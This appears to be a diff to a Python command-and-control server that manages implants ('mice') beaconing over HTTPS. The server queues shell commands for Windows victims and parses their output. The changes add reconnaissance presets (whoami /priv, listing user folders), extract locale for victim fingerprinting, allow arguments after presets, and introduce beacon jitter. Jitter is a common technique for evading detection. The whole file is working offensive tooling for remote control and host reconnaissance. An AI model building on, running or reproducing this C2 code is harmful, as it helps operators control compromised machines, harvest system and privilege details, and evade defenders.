@@ -47,7 +47,7 @@ MODULES = {}
 
 PRESETS = {
     'ppid': 'powershell -nop -c "$a=Get-CimInstance Win32_Process;$m=$a|?{$_.ProcessId -eq $PID};$c=$a|?{$_.ProcessId -eq $m.ParentProcessId};$h=$a|?{$_.ProcessId -eq $c.ParentProcessId};$h.Name+\' PID:\'+[string]$h.ProcessId"',
-    'info': 'hostname & whoami & systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type"',
+    'info': 'hostname & whoami & systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type" /C:"System Locale"',
     'ps': 'tasklist',
     'netstat': 'netstat -ano',
     'env': 'set',
@@ -58,6 +58,10 @@ PRESETS = {
     'shares': 'net share',
     'arp': 'arp -a',
     'av': 'sc query Windefend',
+    'whoami': 'whoami',
+    'priv': 'whoami /priv',
+    'ls':'dir',
+    'dir:users':'dir c:\\users',
 }
 
 def load_modules():
@@ -83,6 +87,7 @@ class Session:
         self.hostname = ''
         self.user = ''
         self.os = ''
+        self.locale = ''
         self.loaded_modules = set()
         self.cmd_capable = False
 
@@ -100,15 +105,21 @@ def log(msg):
     console.print(msg)
 
 def _parse_fingerprint(session, output):
+    if 'OS Name:' not in output:
+        return
     lines = [l.strip() for l in output.strip().splitlines() if l.strip()]
     try:
+        got_host = False
         for l in lines:
             if l.startswith('OS Name:'):
                 session.os = l.split(':', 1)[1].strip().replace('Microsoft ', '')
-            elif '\\' in l and not l.startswith('OS'):
+            elif l.startswith('System Locale:'):
+                session.locale = l.split(':', 1)[1].strip().split(';')[0]
+            elif '\\' in l and not l.startswith('OS') and not l.startswith('System'):
                 session.user = l
-            elif not session.hostname and l and not l.startswith('OS') and '\\' not in l and ':' not in l:
+            elif not got_host and not l.startswith('OS') and not l.startswith('System') and '\\' not in l and ':' not in l:
                 session.hostname = l
+                got_host = True
     except Exception:
         pass
 
@@ -126,7 +137,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                     SESSION_COUNTER += 1
                     new_session = True
             if new_session:
-                log(f"[red3]⚞^. .^⚟[/red3][grey58]    ┃ {session.id}: [/grey58][sky_blue2]{client_ip}\n[/sky_blue2]")
+                log(f"[red3]⚞^. .^⚟[/red3][grey58]    ┃ [/grey58][red3]☼[/red3] [grey58]{session.id}: [/grey58][sky_blue2]{client_ip}\n[/sky_blue2]")
                 if hasattr(C2Handler, '_pt_completer') and C2Handler._pt_completer:
                     C2Handler._pt_completer.words = COMMANDS + list(PRESETS.keys()) + list(MODULES.keys()) + [str(s) for s in SESSIONS.keys()]
             
@@ -251,11 +262,12 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                     if not session.cmd_capable:
                         session.cmd_capable = True
                         session.loaded_modules.add('pipes')
-                    if not session.hostname:
-                        _parse_fingerprint(session, decoded)
-                    log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'════════'*10}[/grey50]\n{decoded}\n[grey50]{'════════'*10}[/grey50]")
+                    _parse_fingerprint(session, decoded)
+                    w = console.width
+                    log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'═'*w}[/grey50]\n{decoded}\n[grey50]{'═'*w}[/grey50]")
                 else:
-                    log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'════════'*10}[/grey50]\n{decoded}\n[grey50]{'════════'*10}[/grey50]")
+                    w = console.width
+                    log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'═'*w}[/grey50]\n{decoded}\n[grey50]{'═'*w}[/grey50]")
             
             try:
                 self.send_response(200)
@@ -344,11 +356,12 @@ def command_input_thread():
                 table.add_column("Host", style="grey58")
                 table.add_column("User", style="grey74")
                 table.add_column("OS", style="grey58")
+                table.add_column("Locale", style="grey74")
                 table.add_column("IP", style="grey74")
                 table.add_column("Seen", style="sky_blue2")
                 for s in SESSIONS.values():
                     last_seen = time.time() - s.last_checkin
-                    table.add_row(str(s.id), s.hostname or '-', s.user or '-', s.os or '-', s.ip, f"{last_seen:.0f}s")
+                    table.add_row(str(s.id), s.hostname or '-', s.user or '-', s.os or '-', s.locale or '-', s.ip, f"{last_seen:.0f}s")
                 console.print(table)
                 continue
 
@@ -432,6 +445,9 @@ def command_input_thread():
 
             if base_cmd in PRESETS:
                 preset_cmd = PRESETS[base_cmd]
+                args = cmd[len(parts[0]):].strip()
+                if args:
+                    preset_cmd = f"{preset_cmd} {args}"
                 session.cmd_queue.append(preset_cmd)
                 console.print(f"[𝒊] Queued: {base_cmd}", style="grey50")
                 continue
@@ -511,11 +527,12 @@ def run():
     if os.path.exists(CERT_FILE) and os.path.exists(KEY_FILE):
         context = _make_ssl_context(CERT_FILE, KEY_FILE)
         httpd.socket = context.wrap_socket(httpd.socket, server_side=True)
+        console.print("")
         console.print("═══════"*8, style="grey42")
         console.print(banner, style="red3")
         console.print("═══════"*8, style="grey42")
         console.print(f"[𝒊] Listening on https://{HOST}:{PORT}", style="grey42")
-        console.print("[𝒊] Mice will beacon every 10s", style="grey42")
+        console.print("[𝒊] Mice will beacon with jitter", style="grey42")
         console.print("═══════"*8, style="grey42")
         sys.stdout.flush()
     else:
